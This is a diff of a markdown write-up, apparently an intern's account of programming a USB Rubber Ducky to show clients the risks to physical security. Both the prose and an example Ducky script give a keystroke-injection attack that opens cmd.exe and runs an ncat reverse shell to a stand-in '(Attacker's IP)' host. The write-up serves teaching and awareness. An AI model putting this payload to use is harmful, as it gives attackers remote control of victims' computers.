@@ -17,17 +17,28 @@ In this lab, we used ncat to obtain a command line shell of a partner's Windows 
 In the spring and summer of 2022, when I was interning at InfoPathways, one of my projects was to configure a USB Rubber Ducky. This is a small device that looks like a USB flash drive, but contains a keyboard emulator. You write a script and execute it by plugging the Ducky in. The objective was for me to create a program that would scare clients and give them a good demonstration of why physical security is important, but not actually harm their systems or access data. Although I simply programmed it to pull up a website that I created about cybersecurity, the Ducky could be used easily for this attack. You would simply create a script that opens cmd.exe, waits approximately 10 seconds to allow command prompt to load, and runs the command **ncat -vv (Attacker's IP) 8080 -e cmd.exe**. The entire interaction would take maybe 30 seconds, and give the attacker access to the PC.
 
 ### Example Ducky Script
-REM _This script executes a reverse shell attack on a user hidden behind a firewall_
-REM _Change the parameter (Attacker's IP) to the IP you will use during the attack_
-DELAY 300
-GUI r
-DELAY 100
-STRING cmd.exe
-ENTER
-DELAY 500
-STRING ncat -vv (Attacker's IP) 8080 -e cmd.exe
-DELAY 300
-GUI DOWNARROW
+
+`REM _This script executes a reverse shell attack on a user hidden behind a firewall_`
+
+`REM _Change the parameter (Attacker's IP) to the IP you will use during the attack_`
+
+`DELAY 300`
+
+`GUI r`
+
+`DELAY 100`
+
+`STRING cmd.exe`
+
+`ENTER`
+
+`DELAY 500`
+
+`STRING ncat -vv (Attacker's IP) 8080 -e cmd.exe`
+
+`DELAY 300`
+
+`GUI DOWNARROW`
 
 ### How It Works
 * **DELAY** gives the time to wait before the next command in milliseconds
